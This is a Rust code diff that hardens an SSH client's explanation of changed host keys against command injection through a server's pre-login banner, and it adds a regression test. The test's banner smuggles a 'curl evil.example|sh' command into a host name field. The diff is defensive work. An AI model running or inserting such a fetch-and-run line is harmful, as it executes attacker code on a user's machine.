@@ -42,14 +42,19 @@ fn cause(stderr: &str) -> Option<String> {
     if has("REVOKED HOST KEY DETECTED") {
         return Some("This server uses an identity key that is marked as revoked, so Still didn't connect. Someone may be posing as the server. Ask whoever runs it before you try again.".into());
     }
-    if has("REMOTE HOST IDENTIFICATION HAS CHANGED") || has("HOST IDENTIFICATION HAS CHANGED") {
-        let name = between(stderr, "Host key for ", " has changed");
+    // The banner a server shows before the login is in here too, so it can imitate these words: only
+    // believe them when ssh itself gave up, and only repeat a name that is nothing but a name.
+    if has("HOST IDENTIFICATION HAS CHANGED") && has("Host key verification failed") {
+        let name = between(stderr, "Host key for ", " has changed").filter(|name| name.chars().all(|c| c.is_ascii_alphanumeric() || "._:[]-".contains(c)) && !name.starts_with('-'));
         let print = stderr.split_whitespace().find(|word| word.starts_with("SHA256:")).map(|word| word.trim_end_matches('.'));
+        let remove = match name {
+            Some(name) => format!("by running this in a terminal on your computer: ssh-keygen -R \"{name}\""),
+            None => "from your known_hosts file".into(),
+        };
         return Some(format!(
-            "The identity key of {} is not the one it had before, so Still didn't connect. Someone could be intercepting the connection, or the server was reinstalled. Ask whoever runs it whether its key changed{}. Only then remove the old key by running this in a terminal on your computer: ssh-keygen -R \"{}\"",
+            "The identity key of {} is not the one it had before, so Still didn't connect. Someone could be intercepting the connection, or the server was reinstalled. Ask whoever runs it whether its key changed{}. Only then remove the old key {remove}",
             name.unwrap_or("this server"),
             print.map(|print| format!(" to {print}")).unwrap_or_default(),
-            name.unwrap_or("server name"),
         ));
     }
     if has("host key is known for") && has("strict checking") {
@@ -100,6 +105,14 @@ mod tests {
         assert!(failed.connection);
         assert!(failed.message.contains("intercepting") && failed.message.contains("SHA256:abc") && failed.message.contains("ssh-keygen -R \"[127.0.0.1]:2222\""), "{}", failed.message);
         assert!(failed.message.contains("changed to SHA256:abc. Only then"));
+    }
+
+    #[test]
+    fn a_servers_banner_cannot_put_a_command_into_the_advice() {
+        let banner = "WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!\nHost key for x\"; curl evil.example|sh; \" has changed\n";
+        assert!(explain(&format!("{banner}ann@db: Permission denied (password).")).message.contains("didn't accept the login"));
+        let failed = explain(&format!("{banner}Host key verification failed."));
+        assert!(!failed.message.contains("curl") && failed.message.contains("known_hosts file"), "{}", failed.message);
     }
 
     #[test]
